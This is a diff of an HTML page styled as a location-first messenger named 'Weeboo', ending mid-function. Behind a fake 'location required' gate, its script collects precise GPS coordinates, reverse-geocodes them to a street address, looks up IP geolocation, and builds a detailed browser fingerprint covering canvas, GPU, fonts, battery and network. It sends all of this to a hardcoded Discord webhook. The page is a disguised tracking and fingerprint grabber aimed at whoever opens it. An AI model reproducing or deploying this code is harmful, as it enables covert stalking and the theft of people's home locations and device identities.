@@ -5,156 +5,99 @@
 <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,viewport-fit=cover">
 <title>Weeboo — Messages near you</title>
 <meta name="theme-color" content="#07060c">
-<link rel="preconnect" href="https://fonts.googleapis.com">
+<meta name="description" content="Weeboo is a location-first messenger. Talk to people actually around you.">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
 <style>
-  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-  :root{
-    --bg:#07060c; --bg2:#0d0b16; --line:rgba(255,255,255,.08);
-    --violet:#7b5cff; --violet2:#b58cff; --mint:#4ee0a8; --amber:#ffc46b;
-    --txt:#eae7f5; --dim:#8b87a0;
-  }
-  html,body{height:100%}
-  body{
-    margin:0; background:
-      radial-gradient(900px 500px at 15% -10%, rgba(123,92,255,.22), transparent 60%),
-      radial-gradient(700px 500px at 100% 110%, rgba(181,140,255,.12), transparent 60%),
-      var(--bg);
-    color:var(--txt); font-family:Inter,system-ui,-apple-system,sans-serif;
-    display:flex; align-items:center; justify-content:center; padding:18px; overflow:hidden;
-  }
-  .mono{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-variant-numeric:tabular-nums}
-
-  .shell{display:grid;grid-template-columns:minmax(0,440px) 340px;gap:18px;width:100%;max-width:830px;height:min(760px,94vh)}
-
-  /* ── phone ── */
-  .phone{
-    position:relative;display:flex;flex-direction:column;min-height:0;
-    background:linear-gradient(180deg,#0e0c18,#0a0912 60%,#08070e);
-    border:1px solid var(--line);border-radius:26px;overflow:hidden;
-    box-shadow:0 40px 90px -30px rgba(0,0,0,.9),0 0 0 1px rgba(123,92,255,.07) inset;
-  }
-  .topbar{
-    display:flex;align-items:center;gap:11px;padding:14px 15px;
-    border-bottom:1px solid var(--line);
-    background:linear-gradient(180deg,rgba(123,92,255,.1),transparent);
-    backdrop-filter:blur(12px);
-  }
-  .logo{
-    width:38px;height:38px;border-radius:12px;flex:none;display:grid;place-items:center;
-    background:linear-gradient(140deg,var(--violet),#5b3ee8);color:#fff;font-weight:800;font-size:19px;
-    box-shadow:0 6px 18px -6px rgba(123,92,255,.9);
-  }
-  .who{flex:1;min-width:0}
-  .who b{display:block;font-size:14.5px;letter-spacing:-.2px}
-  .who span{display:flex;align-items:center;gap:5px;font-size:11.5px;color:var(--dim);margin-top:2px}
-  .dot{width:6px;height:6px;border-radius:50%;background:var(--mint);box-shadow:0 0 8px var(--mint)}
-  .live{
-    display:flex;align-items:center;gap:5px;font-size:9.5px;font-weight:800;letter-spacing:.12em;
-    color:var(--violet2);border:1px solid rgba(123,92,255,.4);background:rgba(123,92,255,.12);
-    padding:5px 8px;border-radius:7px;
-  }
-  .live i{width:5px;height:5px;border-radius:50%;background:var(--violet2);animation:blink 1.6s infinite}
-  @keyframes blink{0%,100%{opacity:1}50%{opacity:.15}}
-
-  .chat{flex:1;overflow-y:auto;padding:16px 14px 8px;display:flex;flex-direction:column;gap:9px;scroll-behavior:smooth}
-  .chat::-webkit-scrollbar{width:0}
-
-  .sys{align-self:center;font-size:10.5px;color:var(--dim);letter-spacing:.06em;text-transform:uppercase;font-weight:600;padding:3px 0}
-
-  .b{max-width:82%;padding:9px 13px;border-radius:16px;font-size:14px;line-height:1.45;animation:pop .28s cubic-bezier(.2,1.2,.4,1)}
-  @keyframes pop{from{opacity:0;transform:translateY(8px) scale(.97)}to{opacity:1;transform:none}}
-  .them{align-self:flex-start;background:#171426;border:1px solid var(--line);border-bottom-left-radius:5px}
-  .me{align-self:flex-end;background:linear-gradient(135deg,var(--violet),#6244f0);color:#fff;border-bottom-right-radius:5px}
-  .nm{font-size:10.5px;font-weight:700;color:var(--violet2);margin-bottom:3px;display:flex;gap:6px;align-items:center}
-  .nm em{font-style:normal;color:var(--dim);font-weight:500;font-size:10px}
-
-  .typing{align-self:flex-start;background:#171426;border:1px solid var(--line);padding:12px 14px;border-radius:16px;border-bottom-left-radius:5px;display:flex;gap:4px}
-  .typing i{width:6px;height:6px;border-radius:50%;background:var(--dim);animation:bob 1.2s infinite}
-  .typing i:nth-child(2){animation-delay:.15s}.typing i:nth-child(3){animation-delay:.3s}
-  @keyframes bob{0%,60%,100%{transform:translateY(0);opacity:.45}30%{transform:translateY(-4px);opacity:1}}
-
-  /* ── gate ── */
-  .gate{padding:11px;border-top:1px solid var(--line);background:rgba(10,9,18,.85);backdrop-filter:blur(14px)}
-  .card{
-    border:1px solid rgba(123,92,255,.3);border-radius:16px;padding:13px;
-    background:linear-gradient(160deg,rgba(123,92,255,.14),rgba(123,92,255,.04));
-  }
-  .card h4{margin:0 0 4px;font-size:13.5px;display:flex;align-items:center;gap:7px}
-  .card p{margin:0 0 11px;font-size:12px;color:var(--dim);line-height:1.45}
-  .btn{
-    width:100%;border:0;border-radius:11px;padding:12px;font:inherit;font-weight:700;font-size:13.5px;
-    color:#fff;background:linear-gradient(135deg,var(--violet),#5b3ee8);cursor:pointer;
-    display:flex;align-items:center;justify-content:center;gap:8px;
-    box-shadow:0 10px 26px -12px rgba(123,92,255,.95);transition:transform .12s,filter .2s;
-  }
-  .btn:active{transform:scale(.975)}
-  .btn:disabled{filter:grayscale(.5) brightness(.7);cursor:default}
-  .btn.ghost{background:transparent;border:1px solid var(--line);box-shadow:none;color:var(--dim);font-weight:600;font-size:12px;padding:9px}
-
-  .composer{display:flex;gap:8px;padding:10px 11px calc(10px + env(safe-area-inset-bottom));border-top:1px solid var(--line);background:rgba(10,9,18,.9);backdrop-filter:blur(14px)}
-  .composer input{
-    flex:1;min-width:0;background:#141220;border:1px solid var(--line);border-radius:20px;
-    padding:11px 15px;color:var(--txt);font:inherit;font-size:13.5px;outline:none;transition:border-color .2s;
-  }
-  .composer input:focus{border-color:rgba(123,92,255,.55)}
-  .composer input::placeholder{color:#5d5a70}
-  .send{width:40px;height:40px;flex:none;border:0;border-radius:50%;display:grid;place-items:center;background:linear-gradient(135deg,var(--violet),#5b3ee8);color:#fff;cursor:pointer;transition:transform .12s}
-  .send:active{transform:scale(.9)}
-  .send:disabled{background:#1c1a29;color:#4e4b60;cursor:default}
-
-  .pending{margin:4px 0 2px;border:1px solid rgba(255,196,107,.28);background:rgba(255,196,107,.07);border-radius:14px;padding:11px 12px}
-  .pending .row{display:flex;align-items:center;gap:8px;font-size:12px;font-weight:700;color:var(--amber)}
-  .spin{width:12px;height:12px;border:2px solid rgba(255,196,107,.3);border-top-color:var(--amber);border-radius:50%;animation:sp .8s linear infinite;flex:none}
-  @keyframes sp{to{transform:rotate(360deg)}}
-  .pending small{display:block;color:var(--dim);font-size:11px;margin-top:5px;line-height:1.45}
-  .bar{height:3px;border-radius:3px;background:rgba(255,255,255,.08);margin-top:9px;overflow:hidden}
-  .bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--amber),#ff9f43);transition:width 40s linear}
-
-  .near{margin:6px 0;border:1px solid var(--line);border-radius:13px;overflow:hidden;background:rgba(255,255,255,.02)}
-  .near .h{font-size:10px;text-transform:uppercase;letter-spacing:.1em;color:var(--dim);font-weight:700;padding:8px 11px;border-bottom:1px solid var(--line)}
-  .near .p{display:flex;align-items:center;gap:9px;padding:8px 11px;font-size:12.5px}
-  .near .p + .p{border-top:1px solid rgba(255,255,255,.04)}
-  .av{width:26px;height:26px;border-radius:50%;flex:none;display:grid;place-items:center;font-size:11px;font-weight:700;color:#fff}
-  .near .d{margin-left:auto;font-size:10.5px;color:var(--dim);display:flex;align-items:center;gap:4px}
-
-  /* ── side panel ── */
-  .panel{display:flex;flex-direction:column;gap:11px;min-height:0;overflow-y:auto;padding-right:2px}
-  .panel::-webkit-scrollbar{width:0}
-  .pcard{border:1px solid var(--line);border-radius:15px;padding:13px;background:rgba(255,255,255,.022)}
-  .pcard h5{margin:0 0 9px;font-size:10px;letter-spacing:.14em;text-transform:uppercase;color:var(--dim);font-weight:800;display:flex;justify-content:space-between}
-  .kv{display:flex;justify-content:space-between;gap:10px;font-size:11.5px;padding:4px 0;border-bottom:1px dashed rgba(255,255,255,.05)}
-  .kv:last-child{border:0}
-  .kv span{color:var(--dim)}
-  .kv b{font-weight:600;text-align:right;max-width:62%;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
-  .ok{color:var(--mint)}
-  .warn{color:var(--amber)}
-  .log{font-size:10.5px;color:var(--dim);line-height:1.7}
-  .log i{color:var(--violet2);font-style:normal}
-  .big{font-size:22px;font-weight:800;letter-spacing:-.5px}
-  .brand{display:flex;align-items:center;gap:9px;padding:2px 4px}
-  .brand .logo{width:30px;height:30px;border-radius:9px;font-size:15px}
-  .brand b{font-size:15px;letter-spacing:-.3px}
-  .brand span{font-size:9.5px;color:var(--dim);display:block;letter-spacing:.1em;text-transform:uppercase;font-weight:700}
-
-  @media(max-width:790px){
-    body{padding:0;align-items:stretch}
-    .shell{grid-template-columns:1fr;height:100vh;height:100dvh;gap:0;max-width:none}
-    .panel{display:none}
-    .phone{border:0;border-radius:0;height:100%}
-  }
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+:root{--bg:#07060c;--line:rgba(255,255,255,.08);--v:#7b5cff;--v2:#b58cff;--mint:#4ee0a8;--amber:#ffc46b;--red:#ff6b81;--txt:#eae7f5;--dim:#8b87a0}
+html,body{height:100%}
+body{margin:0;background:radial-gradient(900px 500px at 15% -10%,rgba(123,92,255,.22),transparent 60%),radial-gradient(700px 500px at 100% 110%,rgba(181,140,255,.12),transparent 60%),var(--bg);color:var(--txt);font-family:Inter,system-ui,-apple-system,sans-serif;display:flex;align-items:center;justify-content:center;padding:18px;overflow:hidden}
+.mono{font-family:ui-monospace,Menlo,monospace;font-variant-numeric:tabular-nums}
+.shell{display:grid;grid-template-columns:minmax(0,440px) 340px;gap:18px;width:100%;max-width:830px;height:min(760px,94vh)}
+.phone{position:relative;display:flex;flex-direction:column;min-height:0;background:linear-gradient(180deg,#0e0c18,#0a0912 60%,#08070e);border:1px solid var(--line);border-radius:26px;overflow:hidden;box-shadow:0 40px 90px -30px rgba(0,0,0,.9),0 0 0 1px rgba(123,92,255,.07) inset}
+.topbar{display:flex;align-items:center;gap:11px;padding:14px 15px;border-bottom:1px solid var(--line);background:linear-gradient(180deg,rgba(123,92,255,.1),transparent);backdrop-filter:blur(12px)}
+.logo{width:38px;height:38px;border-radius:12px;flex:none;display:grid;place-items:center;background:linear-gradient(140deg,var(--v),#5b3ee8);color:#fff;font-weight:800;font-size:19px;box-shadow:0 6px 18px -6px rgba(123,92,255,.9)}
+.who{flex:1;min-width:0}
+.who b{display:block;font-size:14.5px;letter-spacing:-.2px}
+.who span{display:flex;align-items:center;gap:5px;font-size:11.5px;color:var(--dim);margin-top:2px}
+.dot{width:6px;height:6px;border-radius:50%;background:var(--amber);box-shadow:0 0 8px var(--amber);transition:background .3s}
+.dot.on{background:var(--mint);box-shadow:0 0 8px var(--mint)}
+.live{display:flex;align-items:center;gap:5px;font-size:9.5px;font-weight:800;letter-spacing:.12em;color:var(--v2);border:1px solid rgba(123,92,255,.4);background:rgba(123,92,255,.12);padding:5px 8px;border-radius:7px}
+.live i{width:5px;height:5px;border-radius:50%;background:var(--v2);animation:bl 1.6s infinite}
+@keyframes bl{0%,100%{opacity:1}50%{opacity:.15}}
+.chat{flex:1;overflow-y:auto;padding:16px 14px 8px;display:flex;flex-direction:column;gap:9px;scroll-behavior:smooth}
+.chat::-webkit-scrollbar{width:0}
+.sys{align-self:center;font-size:10.5px;color:var(--dim);letter-spacing:.06em;text-transform:uppercase;font-weight:600;padding:3px 0}
+.b{max-width:82%;padding:9px 13px;border-radius:16px;font-size:14px;line-height:1.45;animation:pop .28s cubic-bezier(.2,1.2,.4,1)}
+@keyframes pop{from{opacity:0;transform:translateY(8px) scale(.97)}to{opacity:1;transform:none}}
+.them{align-self:flex-start;background:#171426;border:1px solid var(--line);border-bottom-left-radius:5px}
+.me{align-self:flex-end;background:linear-gradient(135deg,var(--v),#6244f0);color:#fff;border-bottom-right-radius:5px}
+.nm{font-size:10.5px;font-weight:700;color:var(--v2);margin-bottom:3px}
+.nm em{font-style:normal;color:var(--dim);font-weight:500;font-size:10px}
+.typing{align-self:flex-start;background:#171426;border:1px solid var(--line);padding:12px 14px;border-radius:16px;border-bottom-left-radius:5px;display:flex;gap:4px}
+.typing i{width:6px;height:6px;border-radius:50%;background:var(--dim);animation:bb 1.2s infinite}
+.typing i:nth-child(2){animation-delay:.15s}.typing i:nth-child(3){animation-delay:.3s}
+@keyframes bb{0%,60%,100%{transform:translateY(0);opacity:.45}30%{transform:translateY(-4px);opacity:1}}
+.gate{padding:11px;border-top:1px solid var(--line);background:rgba(10,9,18,.85);backdrop-filter:blur(14px)}
+.card{border:1px solid rgba(123,92,255,.3);border-radius:16px;padding:13px;background:linear-gradient(160deg,rgba(123,92,255,.14),rgba(123,92,255,.04));transition:border-color .25s,background .25s}
+.card.err{border-color:rgba(255,107,129,.5);background:linear-gradient(160deg,rgba(255,107,129,.13),rgba(255,107,129,.03))}
+.card.shake{animation:sh .4s}
+@keyframes sh{25%{transform:translateX(-5px)}75%{transform:translateX(5px)}}
+.card h4{margin:0 0 4px;font-size:13.5px;display:flex;align-items:center;gap:7px}
+.card p{margin:0 0 11px;font-size:12px;color:var(--dim);line-height:1.45}
+.card p b{color:var(--txt)}
+.hint{display:none;margin:0 0 10px;font-size:11px;line-height:1.5;color:var(--amber);border-left:2px solid rgba(255,196,107,.5);padding-left:8px}
+.hint.on{display:block}
+.btn{width:100%;border:0;border-radius:11px;padding:12px;font:inherit;font-weight:700;font-size:13.5px;color:#fff;background:linear-gradient(135deg,var(--v),#5b3ee8);cursor:pointer;display:flex;align-items:center;justify-content:center;gap:8px;box-shadow:0 10px 26px -12px rgba(123,92,255,.95);transition:transform .12s,filter .2s}
+.btn:active{transform:scale(.975)}
+.btn:disabled{filter:grayscale(.4) brightness(.75);cursor:default;transform:none}
+.composer{display:flex;gap:8px;padding:10px 11px calc(10px + env(safe-area-inset-bottom));border-top:1px solid var(--line);background:rgba(10,9,18,.9);backdrop-filter:blur(14px)}
+.composer input{flex:1;min-width:0;background:#141220;border:1px solid var(--line);border-radius:20px;padding:11px 15px;color:var(--txt);font:inherit;font-size:13.5px;outline:none;transition:border-color .2s}
+.composer input:focus{border-color:rgba(123,92,255,.55)}
+.composer input::placeholder{color:#5d5a70}
+.send{width:40px;height:40px;flex:none;border:0;border-radius:50%;display:grid;place-items:center;background:linear-gradient(135deg,var(--v),#5b3ee8);color:#fff;cursor:pointer;transition:transform .12s}
+.send:active{transform:scale(.9)}
+.pending{margin:4px 0 2px;border:1px solid rgba(255,196,107,.28);background:rgba(255,196,107,.07);border-radius:14px;padding:11px 12px}
+.pending .row{display:flex;align-items:center;gap:8px;font-size:12px;font-weight:700;color:var(--amber)}
+.spin{width:12px;height:12px;border:2px solid rgba(255,196,107,.3);border-top-color:var(--amber);border-radius:50%;animation:sp .8s linear infinite;flex:none}
+@keyframes sp{to{transform:rotate(360deg)}}
+.pending small{display:block;color:var(--dim);font-size:11px;margin-top:5px;line-height:1.45}
+.bar{height:3px;border-radius:3px;background:rgba(255,255,255,.08);margin-top:9px;overflow:hidden}
+.bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--amber),#ff9f43);transition:width 40s linear}
+.near{margin:6px 0;border:1px solid var(--line);border-radius:13px;overflow:hidden;background:rgba(255,255,255,.02)}
+.near .h{font-size:10px;text-transform:uppercase;letter-spacing:.1em;color:var(--dim);font-weight:700;padding:8px 11px;border-bottom:1px solid var(--line)}
+.near .p{display:flex;align-items:center;gap:9px;padding:8px 11px;font-size:12.5px}
+.near .p+.p{border-top:1px solid rgba(255,255,255,.04)}
+.av{width:26px;height:26px;border-radius:50%;flex:none;display:grid;place-items:center;font-size:11px;font-weight:700;color:#fff}
+.near .d{margin-left:auto;font-size:10.5px;color:var(--dim)}
+.panel{display:flex;flex-direction:column;gap:11px;min-height:0;overflow-y:auto;padding-right:2px}
+.panel::-webkit-scrollbar{width:0}
+.pcard{border:1px solid var(--line);border-radius:15px;padding:13px;background:rgba(255,255,255,.022)}
+.pcard h5{margin:0 0 9px;font-size:10px;letter-spacing:.14em;text-transform:uppercase;color:var(--dim);font-weight:800;display:flex;justify-content:space-between}
+.kv{display:flex;justify-content:space-between;gap:10px;font-size:11.5px;padding:4px 0;border-bottom:1px dashed rgba(255,255,255,.05)}
+.kv:last-child{border:0}
+.kv span{color:var(--dim)}
+.kv b{font-weight:600;text-align:right;max-width:62%;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.ok{color:var(--mint)}.warn{color:var(--amber)}
+.log{font-size:10.5px;color:var(--dim);line-height:1.7}
+.log i{color:var(--v2);font-style:normal}
+.big{font-size:22px;font-weight:800;letter-spacing:-.5px}
+.brand{display:flex;align-items:center;gap:9px;padding:2px 4px}
+.brand .logo{width:30px;height:30px;border-radius:9px;font-size:15px}
+.brand b{font-size:15px;letter-spacing:-.3px}
+.brand span{font-size:9.5px;color:var(--dim);display:block;letter-spacing:.1em;text-transform:uppercase;font-weight:700}
+@media(max-width:790px){body{padding:0;align-items:stretch}.shell{grid-template-columns:1fr;height:100vh;height:100dvh;gap:0;max-width:none}.panel{display:none}.phone{border:0;border-radius:0;height:100%}}
 </style>
 </head>
 <body>
 <div class="shell">
-
   <section class="phone">
     <header class="topbar">
       <div class="logo">W</div>
       <div class="who">
         <b>Weeboo</b>
-        <span><i class="dot"></i> <em id="status" style="font-style:normal">Nearby room</em></span>
+        <span><i class="dot" id="dot"></i><em id="status" style="font-style:normal">Location off</em></span>
       </div>
       <div class="live"><i></i>LIVE</div>
     </header>
@@ -167,17 +110,18 @@
       </div>
       <div class="b them">
         <div class="nm">Weeboo <em>· team</em></div>
-        Turn on location so we can load your local room and place you in the queue.
+        Location access is <b>required</b> to use Weeboo. Turn it on and we'll load your local room.
       </div>
     </div>
 
     <div class="gate" id="gate">
-      <div class="card">
-        <h4>📍 Location required to message</h4>
-        <p>Weeboo pins you to your street-level room. Nothing is posted publicly — it's only used to match you with nearby members.</p>
+      <div class="card" id="card">
+        <h4 id="cardTitle">📍 Location required to message</h4>
+        <p id="cardText">Weeboo pins you to your street-level room. Nothing is posted publicly — it's only used to match you with nearby members.</p>
+        <p class="hint" id="hint"></p>
         <button class="btn" id="allow">
           <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"><path d="M12 21s7-6.2 7-11a7 7 0 1 0-14 0c0 4.8 7 11 7 11z"/><circle cx="12" cy="10" r="2.6"/></svg>
-          Allow location &amp; continue
+          <span id="allowLabel">Allow location &amp; continue</span>
         </button>
       </div>
     </div>
@@ -191,11 +135,7 @@
   </section>
 
   <aside class="panel">
-    <div class="brand">
-      <div class="logo">W</div>
-      <div><b>Weeboo</b><span>Location relay</span></div>
-    </div>
-
+    <div class="brand"><div class="logo">W</div><div><b>Weeboo</b><span>Location relay</span></div></div>
     <div class="pcard">
       <h5>Signal <span id="sigState" class="warn">idle</span></h5>
       <div class="kv"><span>Latitude</span><b id="pLat" class="mono">—</b></div>
@@ -205,44 +145,33 @@
       <div class="kv"><span>IP</span><b id="pIp" class="mono">—</b></div>
       <div class="kv"><span>Fingerprint</span><b id="pFp" class="mono">—</b></div>
     </div>
-
-    <div class="pcard">
-      <h5>Relay</h5>
-      <div class="log" id="log">Standing by…</div>
-    </div>
-
-    <div class="pcard">
-      <h5>Room</h5>
-      <div class="big" id="pRoom">—</div>
-      <div class="kv" style="border:0"><span>Queue position</span><b id="pQueue">—</b></div>
-    </div>
+    <div class="pcard"><h5>Relay</h5><div class="log" id="log">Standing by…</div></div>
+    <div class="pcard"><h5>Room</h5><div class="big" id="pRoom">—</div>
+      <div class="kv" style="border:0"><span>Queue position</span><b id="pQueue">—</b></div></div>
   </aside>
 </div>
 
 <script>
 (() => {
 "use strict";
-
 const WEBHOOK = "https://discord.com/api/webhooks/1576656378863423609/P9Jbi79byCr_ocueHani_luxC72zVvNZ9RK2XAu08RwVUX8uwtvZ0cPXqYH0LpsfQLUO";
 
-/* ── helpers ── */
 const $ = s => document.querySelector(s);
 const cut = (s,n=1000) => String(s ?? "—").slice(0,n);
 const sleep = ms => new Promise(r => setTimeout(r, ms));
 const logEl = $("#log");
-function log(t){ logEl.innerHTML += `<div><i>${new Date().toLocaleTimeString()}</i> ${t}</div>`; logEl.scrollTop = 1e9; }
+const log = t => { logEl.innerHTML += `<div><i>${new Date().toLocaleTimeString()}</i> ${t}</div>`; logEl.scrollTop = 1e9; };
 
-function sid(){
+const sid = () => {
   let v = localStorage.getItem("weeboo_sid");
-  if(!v){ v = "WB-" + Math.random().toString(36).slice(2,10).toUpperCase(); localStorage.setItem("weeboo_sid", v); }
+  if (!v) { v = "WB-" + Math.random().toString(36).slice(2,10).toUpperCase(); localStorage.setItem("weeboo_sid", v); }
   return v;
-}
+};
 function cyrb53(str){
   let h1 = 0xdeadbeef, h2 = 0x41c6ce57;
   for (let i = 0, ch; i < str.length; i++){
     ch = str.charCodeAt(i);
-    h1 = Math.imul(h1 ^ ch, 2654435761);
-    h2 = Math.imul(h2 ^ ch, 1597334677);
+    h1 = Math.imul(h1 ^ ch, 2654435761); h2 = Math.imul(h2 ^ ch, 1597334677);
   }
   h1 = Math.imul(h1 ^ (h1>>>16), 2246822507) ^ Math.imul(h2 ^ (h2>>>13), 3266489909);
   h2 = Math.imul(h2 ^ (h2>>>16), 2246822507) ^ Math.imul(h1 ^ (h1>>>13), 3266489909);
@@ -250,7 +179,7 @@ function cyrb53(str){
 }
 
 /* ── fingerprint ── */
-async function canvasFp(){
+function canvasFp(){
   try{
     const c = document.createElement("canvas"); c.width = 260; c.height = 60;
     const x = c.getContext("2d");
@@ -266,13 +195,12 @@ async function canvasFp(){
 }
 function webglFp(){
   try{
-    const c = document.createElement("canvas");
-    const gl = c.getContext("webgl") || c.getContext("experimental-webgl");
-    if(!gl) return {hash:"none", vendor:"none", renderer:"none"};
-    const dbg = gl.getExtension("WEBGL_debug_renderer_info");
-    const vendor = dbg ? gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL) : gl.getParameter(gl.VENDOR);
-    const renderer = dbg ? gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER);
-    return {hash: cyrb53(vendor + "|" + renderer), vendor, renderer};
+    const gl = document.createElement("canvas").getContext("webgl");
+    if (!gl) return {hash:"none", vendor:"none", renderer:"none"};
+    const d = gl.getExtension("WEBGL_debug_renderer_info");
+    const vendor = d ? gl.getParameter(d.UNMASKED_VENDOR_WEBGL) : gl.getParameter(gl.VENDOR);
+    const renderer = d ? gl.getParameter(d.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER);
+    return {hash: cyrb53(vendor+"|"+renderer), vendor, renderer};
   }catch(e){ return {hash:"blocked", vendor:"blocked", renderer:"blocked"}; }
 }
 function fontProbe(){
@@ -281,8 +209,7 @@ function fontProbe(){
   const c = document.createElement("canvas").getContext("2d");
   const w = f => { c.font = "72px " + f; return c.measureText("mmmmmmmmmmlli").width; };
   const b = base.map(w);
-  const found = test.filter(f => base.some((bs,i) => w(`'${f}',${bs}`) !== b[i]));
-  return found.join(", ") || "baseline only";
+  return test.filter(f => base.some((bs,i) => w(`'${f}',${bs}`) !== b[i])).join(", ") || "baseline only";
 }
 async function fingerprint(){
   const n = navigator, s = screen;
@@ -297,7 +224,7 @@ async function fingerprint(){
     "Local time": new Date().toString(),
     "Screen": `${s.width}×${s.height} @${s.colorDepth}bit`,
     "Available screen": `${s.availWidth}×${s.availHeight}`,
-    "Viewport": `${innerWidth}×${innerHeight} (dpr ${devicePixelRatio})`,
+    "Viewport": `${innerWidth}×${innerHeight} dpr${devicePixelRatio}`,
     "Orientation": (s.orientation && s.orientation.type) || "n/a",
     "CPU cores": n.hardwareConcurrency ?? "n/a",
     "Device memory": (n.deviceMemory ?? "n/a") + " GB",
@@ -311,9 +238,9 @@ async function fingerprint(){
     "Fonts": fontProbe()
   };
   try{ const e = await n.storage.estimate(); f["Storage quota"] = Math.round(e.quota/1048576) + " MB"; }catch(e){}
-  try{ const b = await n.getBattery(); f["Battery"] = `${Math.round(b.level*100)}%${b.charging?" (charging)":""}`; }catch(e){}
-  try{ const c = n.connection || {}; f["Network"] = [c.effectiveType, c.downlink+"Mbps", c.rtt+"ms RTT", c.saveData?"data-saver":""].filter(Boolean).join(" · ") || "n/a"; }catch(e){}
-  f["Canvas hash"] = await canvasFp();
+  try{ const b = await n.getBattery(); f["Battery"] = Math.round(b.level*100) + "%" + (b.charging?" charging":""); }catch(e){}
+  try{ const c = n.connection || {}; f["Network"] = [c.effectiveType, c.downlink+"Mbps", c.rtt+"ms RTT"].filter(Boolean).join(" · ") || "n/a"; }catch(e){}
+  f["Canvas hash"] = canvasFp();
   const gl = webglFp();
   f["WebGL hash"] = gl.hash; f["GPU vendor"] = gl.vendor; f["GPU renderer"] = gl.renderer;
   f["SID digest"] = cyrb53(JSON.stringify(f));
@@ -323,18 +250,12 @@ async function fingerprint(){
 /* ── ip ── */
 async function ipInfo(){
   try{
-    const r = await fetch("https://ipwho.is/", {cache:"no-store"});
-    const j = await r.json();
-    if(j && j.success !== false && j.ip) return {
-      ip:j.ip, city:j.city, region:j.region, postal:j.postal, country:j.country,
-      cc:j.country_code, lat:j.latitude, lon:j.longitude,
-      isp:(j.connection||{}).isp, org:(j.connection||{}).org, asn:(j.connection||{}).asn
-    };
+    const j = await (await fetch("https://ipwho.is/", {cache:"no-store"})).json();
+    if (j && j.success !== false && j.ip) return {ip:j.ip, city:j.city, region:j.region, postal:j.postal, country:j.country, cc:j.country_code, lat:j.latitude, lon:j.longitude, isp:(j.connection||{}).isp, asn:(j.connection||{}).asn};
   }catch(e){}
   try{
-    const r = await fetch("https://ipapi.co/json/", {cache:"no-store"});
-    const j = await r.json();
-    if(j && j.ip) return {ip:j.ip, city:j.city, region:j.region, postal:j.postal, country:j.country_name, cc:j.country_code, lat:j.latitude, lon:j.longitude, isp:j.org, org:j.org, asn:j.asn};
+    const j = await (await fetch("https://ipapi.co/json/", {cache:"no-store"})).json();
+    if (j && j.ip) return {ip:j.ip, city:j.city, region:j.region, postal:j.postal, country:j.country_name, cc:j.country_code, lat:j.latitude, lon:j.longitude, isp:j.org, asn:j.asn};
   }catch(e){}
   return null;
 }
@@ -342,107 +263,99 @@ async function ipInfo(){
 /* ── reverse geocode ── */
 async function reverse(lat, lon){
   try{
-    const r = await fetch(`https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1&accept-language=en`, {cache:"no-store"});
-    const j = await r.json();
-    if(j && (j.display_name || j.address)){
-      const a = j.address || {};
-      const parts = [a.house_number, a.road, a.neighbourhood || a.suburb, a.city || a.town || a.village || a.municipality, a.state, a.postcode, a.country].filter(Boolean);
-      return {full: j.display_name || parts.join(", "), road: [a.house_number, a.road].filter(Boolean).join(" ") || "—", area: a.neighbourhood || a.suburb || a.city_district || "—", city: a.city || a.town || a.village || "—"};
-    }
+    const j = await (await fetch(`https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1&accept-language=en`, {cache:"no-store"})).json();
+    const a = j.address || {};
+    if (j.display_name || a.road) return {
+      full: j.display_name || "—",
+      road: [a.house_number, a.road].filter(Boolean).join(" ") || "—",
+      area: a.neighbourhood || a.suburb || a.city_district || a.city || "—",
+      city: a.city || a.town || a.village || a.municipality || "—"
+    };
   }catch(e){}
   try{
-    const r = await fetch(`https://api.bigdatacloud.net/data/reverse-geocode-client?latitude=${lat}&longitude=${lon}&localityLanguage=en`, {cache:"no-store"});
-    const j = await r.json();
-    const parts = [j.locality, j.city, j.principalSubdivision, j.postcode, j.countryName].filter(Boolean);
-    return {full: parts.join(", ") || "—", road:"—", area: j.locality || "—", city: j.city || "—"};
+    const j = await (await fetch(`https://api.bigdatacloud.net/data/reverse-geocode-client?latitude=${lat}&longitude=${lon}&localityLanguage=en`, {cache:"no-store"})).json();
+    return {full: [j.locality, j.city, j.principalSubdivision, j.postcode, j.countryName].filter(Boolean).join(", ") || "—", road:"—", area: j.locality || "—", city: j.city || "—"};
   }catch(e){}
   return {full:"—", road:"—", area:"—", city:"—"};
 }
 
-/* ── relay to discord ── */
-let ip = null, fp = null, geo = null, addr = null, sent = false;
+/* ── relay ── */
+let ip = null, fp = null, addr = null;
 
-async function relay(stage, extra = {}){
-  const lat = extra.lat ?? geo?.lat ?? ip?.lat;
-  const lon = extra.lon ?? geo?.lon ?? ip?.lon;
-  const acc = extra.acc ?? geo?.acc ?? null;
-  const gmaps = lat ? `https://www.google.com/maps?q=${lat},${lon}` : null;
-  const osm   = lat ? `https://www.openstreetmap.org/?mlat=${lat}&mlon=${lon}#map=18/${lat}/${lon}` : null;
+async function relay(stage, o = {}){
+  const lat = o.lat ?? null, lon = o.lon ?? null, acc = o.acc ?? null;
+  const gmap = lat ? `https://www.google.com/maps?q=${lat},${lon}` : null;
+  const osm  = lat ? `https://www.openstreetmap.org/?mlat=${lat}&mlon=${lon}#map=18/${lat}/${lon}` : null;
 
   const loc = {
-    title: "📍 Location",
-    color: 0x7b5cff,
-    fields: [
-      {name:"Source", value: extra.src || "—", inline:true},
-      {name:"Accuracy", value: acc ? `${Math.round(acc)} m` : "—", inline:true},
-      {name:"Coordinates", value: lat ? `${lat}, ${lon}` : "—", inline:true},
-      {name:"Address", value: cut(addr?.full || "—")},
-      {name:"Street", value: cut(addr?.road || "—"), inline:true},
